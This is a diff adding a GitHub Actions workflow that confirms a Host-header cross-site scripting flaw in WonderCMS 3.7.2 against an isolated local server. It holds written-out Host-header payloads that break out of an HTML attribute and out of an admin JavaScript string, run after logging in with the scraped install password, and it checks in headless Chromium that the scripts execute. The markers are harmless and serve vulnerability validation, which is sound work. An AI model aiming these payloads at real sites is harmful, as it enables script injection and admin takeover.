@@ -1,0 +1,136 @@
+name: Host Header XSS Validation
+
+on:
+  push:
+    branches:
+      - "security-validation/host-header-xss"
+    paths:
+      - ".github/workflows/host-header-xss.yml"
+      - "index.php"
+      - "themes/**"
+      - "version"
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  live-host-header-tests:
+    name: Live HTTP and Chromium validation (PHP 8.4)
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: Check out exact branch revision
+        uses: actions/checkout@v4
+
+      - name: Set up PHP with WonderCMS requirements
+        uses: shivammathur/setup-php@v2
+        with:
+          php-version: '8.4'
+          extensions: curl, mbstring, zip, fileinfo
+          coverage: none
+
+      - name: Verify target version and PHP syntax
+        run: |
+          test "$(tr -d '[:space:]' < version)" = "3.7.2"
+          php -l index.php
+          php -l themes/sky/theme.php
+          php -r 'foreach (["curl","mbstring","zip"] as $e) { if (!extension_loaded($e)) { fwrite(STDERR, "Missing PHP extension: $e\\n"); exit(1); } }'
+
+      - name: Prepare isolated fresh installation
+        run: |
+          rm -rf "$RUNNER_TEMP/wcms-site"
+          mkdir -p "$RUNNER_TEMP/wcms-site"
+          cp index.php .htaccess "$RUNNER_TEMP/wcms-site/"
+          cp -R themes "$RUNNER_TEMP/wcms-site/"
+          cd "$RUNNER_TEMP/wcms-site"
+          php -d display_errors=1 -d error_reporting=-1 -S 127.0.0.1:8097 -t . > "$RUNNER_TEMP/wcms-server.log" 2>&1 &
+          echo $! > "$RUNNER_TEMP/wcms-server.pid"
+          for i in $(seq 1 50); do
+            if curl -fsS http://127.0.0.1:8097/ -o "$RUNNER_TEMP/baseline.html"; then break; fi
+            sleep 0.2
+          done
+          grep -qi '<html' "$RUNNER_TEMP/baseline.html"
+          if grep -qiE 'Warning:|Deprecated:|Notice:|Fatal error' "$RUNNER_TEMP/baseline.html"; then
+            cat "$RUNNER_TEMP/baseline.html"
+            exit 1
+          fi
+
+      - name: Baseline Host produces ordinary URL output
+        run: |
+          curl -fsS -H 'Host: baseline.example' http://127.0.0.1:8097/ -o "$RUNNER_TEMP/baseline-host.html"
+          grep -Fq 'content="http://baseline.example/' "$RUNNER_TEMP/baseline-host.html"
+          ! grep -Fq '<script>window.__wcms_public_xss' "$RUNNER_TEMP/baseline-host.html"
+
+      - name: Test forged Host response for HTML attribute breakout
+        run: |
+          curl -sS -H 'Host: xss.example"><script>window.__wcms_public_xss=1</script><x a="' \
+            http://127.0.0.1:8097/ -o "$RUNNER_TEMP/public-host-payload.html"
+          grep -Fq '<script>window.__wcms_public_xss=1</script>' "$RUNNER_TEMP/public-host-payload.html"
+          echo "CONFIRMED: crafted Host value is reflected as executable script markup in the public HTML response."
+
+      - name: Authenticate and test admin JavaScript string breakout
+        run: |
+          cd "$RUNNER_TEMP/wcms-site"
+          PASSWORD=$(grep -oP 'everything is: <b>\\K[^<]+' "$RUNNER_TEMP/baseline.html" | head -n1)
+          test -n "$PASSWORD" || { echo "Could not extract first-install password"; exit 1; }
+          curl -sS -c "$RUNNER_TEMP/admin.cookies" -b "$RUNNER_TEMP/admin.cookies" \
+            -X POST --data-urlencode "password=$PASSWORD" \
+            'http://127.0.0.1:8097/?page=loginURL' -o "$RUNNER_TEMP/login-response.html"
+          curl -sS -c "$RUNNER_TEMP/admin.cookies" -b "$RUNNER_TEMP/admin.cookies" \
+            -H 'Host: xss.example";window.__wcms_admin_xss=1;//' \
+            http://127.0.0.1:8097/ -o "$RUNNER_TEMP/admin-host-payload.html"
+          grep -Fq 'id="settingsModal"' "$RUNNER_TEMP/admin-host-payload.html"
+          grep -Fq 'const rootURL = "http://xss.example";window.__wcms_admin_xss=1;//' "$RUNNER_TEMP/admin-host-payload.html"
+          echo "CONFIRMED: authenticated admin response contains the injected JavaScript statement."
+
+      - name: Execute captured response bodies in Chromium
+        run: |
+          python -m pip install --disable-pip-version-check playwright
+          python -m playwright install --with-deps chromium
+          cat > "$RUNNER_TEMP/check_browser.py" <<'PY'
+          from pathlib import Path
+          from playwright.sync_api import sync_playwright
+
+          root = Path(__import__("os").environ["RUNNER_TEMP"])
+          cases = [
+              ("public-host-payload.html", "__wcms_public_xss"),
+              ("admin-host-payload.html", "__wcms_admin_xss"),
+          ]
+          with sync_playwright() as p:
+              browser = p.chromium.launch()
+              for filename, marker in cases:
+                  page = browser.new_page()
+                  page.route("**/*", lambda route: route.abort() if route.request.url.startswith(("http://", "https://")) else route.continue_())
+                  page.set_content((root / filename).read_text(), wait_until="domcontentloaded")
+                  page.wait_for_timeout(250)
+                  value = page.evaluate(f"window.{marker} === 1")
+                  print(f"{filename}: JavaScript executed = {value}")
+                  if not value:
+                      raise SystemExit(f"FAIL: {marker} did not execute")
+                  page.close()
+              browser.close()
+          PY
+          python "$RUNNER_TEMP/check_browser.py"
+
+      - name: Save HTTP responses and server log as evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: wondercms-3.7.2-host-header-xss-evidence
+          path: |
+            ${{ runner.temp }}/baseline.html
+            ${{ runner.temp }}/baseline-host.html
+            ${{ runner.temp }}/public-host-payload.html
+            ${{ runner.temp }}/login-response.html
+            ${{ runner.temp }}/admin-host-payload.html
+            ${{ runner.temp }}/wcms-server.log
+          if-no-files-found: warn
+          retention-days: 14
+
+      - name: Stop isolated PHP server
+        if: always()
+        run: |
+          if [ -f "$RUNNER_TEMP/wcms-server.pid" ]; then
+            kill "$(cat "$RUNNER_TEMP/wcms-server.pid")" 2>/dev/null || true
+          fi
